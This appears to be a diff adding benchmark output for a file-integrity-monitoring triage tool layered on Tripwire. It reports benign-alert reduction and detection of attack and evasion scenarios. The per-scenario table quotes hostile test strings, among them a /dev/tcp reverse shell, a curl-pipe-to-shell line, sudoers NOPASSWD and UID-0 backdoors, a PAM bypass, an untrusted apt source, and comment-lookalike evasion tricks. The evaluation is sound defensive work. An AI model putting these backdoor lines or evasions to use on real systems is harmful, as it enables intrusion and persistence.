@@ -1,0 +1,95 @@
+scenarios: 38 benign, 23 attack, 25 evasion; errors: []
+
+BENIGN workload: Tripwire (real) reported 46 objects (41 excluding directory entries) across 38 scenarios
+config | analyst alerts (>=alert) | digest | suppressed | scenarios with >=1 alert | reduction vs Tripwire
+tripwire  |  46 |   0 |   0 | 38/38 |   0.0%
+t0        |  34 |   1 |  11 | 32/38 |  26.1%
+t0+t1     |  20 |   1 |  25 | 18/38 |  56.5%
+no_t0     |  17 |   9 |  20 | 13/38 |  63.0%
+full      |  12 |   9 |  25 | 10/38 |  73.9%
+
+Benign by group (full layer): scenarios -> events by tier
+cosmetic   scen=16 tw_objs= 16 suppress=16 digest=0 alert=0 critical=0
+digest     scen= 9 tw_objs=  9 suppress=0 digest=9 alert=0 critical=0
+package    scen= 3 tw_objs=  5 suppress=5 digest=0 alert=0 critical=0
+residual   scen=10 tw_objs= 16 suppress=4 digest=0 alert=12 critical=0
+
+Expectation mismatches (full):
+  none
+
+DETECTION (scenario detected if >=1 event at tier alert or critical in final step)
+set | n | t0 | t0+t1 | no_t0 | full
+attacks  | 23 | 23/23 | 23/23 | 23/23 | 23/23
+evasion  | 25 | 25/25 | 25/25 | 25/25 | 25/25
+missed: {'t0': [], 't0+t1': [], 'no_t0': [], 'full': []}
+
+Per-scenario detail for attacks/evasion (full): max tier and first reason
+  M01  DET critical root authorized_keys: attacker key appended (T1098.004) | added ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAttackerKeyAttackerKeyAttackerKey0000 +'ssh-ed2
+  M02  DET critical sudoers: NOPASSWD backdoor user (T1548.003) | added backdoor +'backdoor ALL=(ALL) NOPASSWD: ALL' [sudo-nopasswd] -> critical
+  M03  DET critical passwd: extra UID-0 account (T1136.001) | added toor +'toor:x:0:0:root:/root:/bin/bash' [passwd-new-account,passwd-uid0] -> critical
+  M04  DET critical ld.so.preload created + hook library (T1574.006) | file_added (file) [default] -> suppress
+  M05  DET critical cron.d beacon (T1053.003) | file_added (file) [default] -> suppress
+  M06  DET critical PAM: pam_permit inserted in sshd (T1556.003) | added auth +'auth sufficient pam_permit.so' [pam-any,pam-bypass] -> critical
+  M07  DET critical sshd PermitRootLogin -> yes | changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical
+  M08  DET critical Tripwire policy edited to exclude /etc/ssh (T1562.001) | protected_change (protected path (integrity-critical for FIM itself)) [builtin-protected] 
+  M09  DET critical Tripwire database overwritten (T1562.001) | protected_change (protected path (integrity-critical for FIM itself)) [builtin-protected] 
+  M10  DET critical fimtriage rules edited to suppress everything | fimtriage integrity failure (layer file modified: rules.yaml); refusing to suppress anythi
+  M11  DET critical snapshot index rewritten so the sshd change vanishes | fimtriage integrity failure (snapshot index signature mismatch); refusing to suppress anyt
+  M12  DET alert    monitor.py: os.system(curl|sh) added (T1059.006) | ast_changed main (executable code changed) [default] -> alert
+  M13  DET critical backup.sh: reverse shell appended (T1059.004) | added bash +'bash -i >& /dev/tcp/203.0.113.9/4444 0>&1' [shell-dangerous] -> critical
+  M14  DET alert    /usr/bin/ls trojaned (no matching package hash) | binary_changed (binary changed and not verified by a package database) [default] -> alert
+  M15  DET critical apt source with trusted=yes appended (T1195.002) | added deb +'deb [trusted=yes] http://evil.example/ubuntu noble main' [apt-insecure-repo] -
+  M16  DET critical setuid bit set on /usr/bin/ls, content unchanged (T1548.001) | metadata (setuid/setgid bit added (0755 -> 4755)) [builtin-setuid] -> critical
+  M17  DET alert    alice authorized_keys replaced by symlink to attacker file | file_added (file) [default] -> suppress
+  M18  DET alert    hosts: archive.ubuntu.com redirected | added 203.0.113.7 +'203.0.113.7 archive.ubuntu.com' [default] -> alert
+  M19  DET alert    sshd: Match User root with password auth appended | added match +'User root' [ssh-include-match] -> alert
+  M20  DET critical sysctl: kernel.core_pattern piped to attacker binary | added kernel.core_pattern +'|/tmp/.x/h %p' [sysctl-kernel-security] -> critical
+  M21  DET critical shadow: root password hash replaced | changed root 'root:$6$rootsalt$Zr0otHashHashHashHashHashHash:19000:0:99...' -> 'root:$6$ev
+  M22  DET alert    group: mallory added to sudo | changed sudo 'sudo:x:27:alice' -> 'sudo:x:27:alice,mallory' [group-privileged] -> alert
+  M23  DET critical legit apt upgrade of ls hides a concurrent UID-0 account | added toor +'toor:x:0:0:root:/root:/bin/bash' [passwd-new-account,passwd-uid0] -> critical
+  E01  DET critical sudoers: '#includedir /tmp/e' (looks like a comment, is a directive) | added #includedir +'#includedir /tmp/e.d' [sudo-include-outside] -> critical
+  E02  DET critical sudoers: '#0 ALL=(ALL) ALL' (uid spec that looks like a comment) | added #0 +'#0 ALL=(ALL) ALL' [sudo-uid-spec] -> critical
+  E03  DET critical backup.sh: 'curl http://x/p#|sh' (mid-word # is not a comment in a she | added curl +'curl http://203.0.113.9/p#|sh' [shell-dangerous] -> critical
+  E04  DET critical sshd: 'PermitRootLogin=yes' (= separator) | changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical
+  E05  DET critical sshd: 'permitrootlogin YES' (case) | changed permitrootlogin 'prohibit-password' -> 'YES' [ssh-root-login] -> critical
+  E06  DET critical sshd: 'PermitRootLogin "yes"' (quoted) | changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical
+  E07  DET critical sshd: tab separator + trailing blanks | changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical
+  E08  DET alert    sshd: 'Match' line moved up (same lines, different first-match semanti | reordered (records moved; order is significant for this file type) [ssh-order] -> alert
+  E09  DET alert    monitor.py: comment containing a bidi override (Trojan Source) | nonprintable (1 new format character(s)) [default] -> alert
+  E10  DET alert    sshd: Banner path with Cyrillic lookalike (low-severity key) | changed banner '/etc/issue.net' -> "'/etc/іssue.net'" [ssh-benign-tuning] -> digest
+  E11  DET alert    monitor.py: os.system dedented out of 'if DEBUG:' (whitespace-only dif | ast_changed main (executable code changed) [default] -> alert
+  E11b DET alert    monitor.py: indentation-only change makes 'return 0' conditional (vali | ast_changed main (executable code changed) [default] -> alert
+  E12  DET critical 2-step: step 1 adds '#PermitRootLogin yes' comment (benign), step 2 re | added permitrootlogin +'yes' [ssh-root-login] -> critical
+  E13  DET critical 3-step low-severity creep: ClientAliveInterval 300 -> 0 via two digest | changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical
+  E14  DET alert    sshd_config with a NUL byte appended (break the parser) | parse_error (NUL byte in text file) [default] -> alert
+  E15  DET alert    sudoers with invalid UTF-8 appended | parse_error (invalid UTF-8: 'utf-8' codec can't decode byte 0xff in position 229: invalid 
+  E16  DET alert    sshd_config padded with 3 MB of comments (resource exhaustion/bypass) | too_large (2097153 bytes) [default] -> alert
+  E17  DET alert    backup.sh: shebang line swapped to attacker interpreter | changed shebang '#!/bin/bash' -> '#!/tmp/.x/sh' [shell-shebang] -> alert
+  E18  DET alert    monitor.py: shebang swapped | shebang_changed shebang '#!/usr/bin/env python3' -> '#!/tmp/.x/py' (interpreter/encoding d
+  E19  DET critical sudoers: NOPASSWD split across a backslash continuation | added ops +'ops ALL=(ALL) NOPASSWD: ALL' [sudo-nopasswd] -> critical
+  E20  DET critical deploy.sh: payload hidden in a here-doc body | changed cat "cat > /etc/myapp/motd <<'EOF'\n<<heredoc>>\nWelcome to myapp" -> "cat > /etc/
+  E21  DET alert    sshd: Include redirected to attacker file | changed include "'/etc/ssh/sshd_config.d/*.conf'" -> '/tmp/e.conf' [ssh-include-match] -> 
+  E22  DET alert    authorized_keys: attacker key hidden behind a decoy quoted option | added ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIAttackerKeyAttackerKeyAttacker99 +'command="ech
+  E23  DET critical cron.d: payload job after a '#'-looking indented line | added job +'* * * * * root /tmp/x' [cron-malicious-looking,cron-new-or-changed] -> critica
+  E24  DET alert    sshd_config made world-writable, content unchanged | metadata (became world-writable (0644 -> 0666)) [builtin-ww] -> alert
+
+Multi-step (salami) scenarios, tiers per step (full):
+  E12: ['suppress'] -> ['critical']
+  E13: ['digest'] -> ['digest'] -> ['critical']
+
+Per-tier contribution on benign alerts: Tripwire -> +T0 -> +T1 -> +T2
+  46 -> 34 -> 20 -> 12
+
+per-object triage latency (full): n=102 median=0.38 ms p95=2.32 ms max=2.8 ms
+
+Benign scenarios that still alert (full):
+  B30 [residual] admin adds a legitimate user (passwd/shadow/group)
+  B31 [residual] admin adds a legitimate weekly cron job
+  B32 [residual] admin edits sshd AllowUsers
+  B33 [residual] admin adds a hosts entry
+  B34 [residual] DHCP rewrites resolv.conf
+  B35 [residual] admin grants ops group restart rights in sudoers
+  B36 [residual] developer changes monitor.py timeout
+  B37 [residual] new app config file of unknown type
+  B38 [residual] vendor apt repository added
+  B19 [residual] editor backup file left behind (sshd_config.bak)
